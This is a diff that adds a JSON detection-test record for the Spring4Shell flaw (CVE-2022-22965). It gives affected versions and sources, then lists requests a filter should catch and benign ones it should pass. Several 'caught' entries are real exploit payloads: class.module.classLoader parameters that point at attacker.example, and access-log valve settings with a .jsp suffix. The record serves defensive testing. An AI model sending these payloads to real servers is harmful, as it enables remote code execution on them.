@@ -1,0 +1,25 @@
+{
+  "id": "VP-0003",
+  "cves": ["CVE-2022-22965"],
+  "title": "Spring4Shell: Spring Framework remote code execution through data binding",
+  "software": "Spring Framework (spring-webmvc or spring-webflux) on JDK 9+, deployed as a WAR on Apache Tomcat",
+  "versions": [">= 5.3.0, <= 5.3.17", "<= 5.2.19.RELEASE"],
+  "fixed": ["5.3.18", "5.2.20.RELEASE"],
+  "sources": [
+    {"kind": "advisory", "url": "https://spring.io/security/cve-2022-22965", "note": "Affected versions and the conditions (JDK 9+, Tomcat, WAR); Spring Boot executable jars aren't exploitable this way"},
+    {"kind": "request-template", "url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2022/CVE-2022-22965.yaml", "licence": "MIT", "note": "class.module.classLoader.resources.context.configFile parameters, in a form body and in the query"}
+  ],
+  "tests": {
+    "caught": [
+      {"name": "the template's form body", "method": "POST", "target": "/", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "class.module.classLoader.resources.context.configFile=http://attacker.example&class.module.classLoader.resources.context.configFile.content.aaa=xxx"},
+      {"name": "the template's query", "method": "GET", "target": "/?class.module.classLoader.resources.context.configFile=https://attacker.example&class.module.classLoader.resources.context.configFile.content.aaa=xxx"},
+      {"name": "the access log valve", "method": "POST", "target": "/app/greeting", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc%7Di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp"},
+      {"name": "under a bean property, other case", "method": "GET", "target": "/users?user.Class.Module.ClassLoader.URLs%5B0%5D=0"}
+    ],
+    "pass": [
+      {"name": "class and module fields", "method": "POST", "target": "/courses", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "class=economy&module=billing&class.module=math"},
+      {"name": "classLoader in a value", "method": "GET", "target": "/search?q=class.module.classLoader"},
+      {"name": "className", "method": "GET", "target": "/widgets?className=btn-primary&module.name=core"}
+    ]
+  }
+}
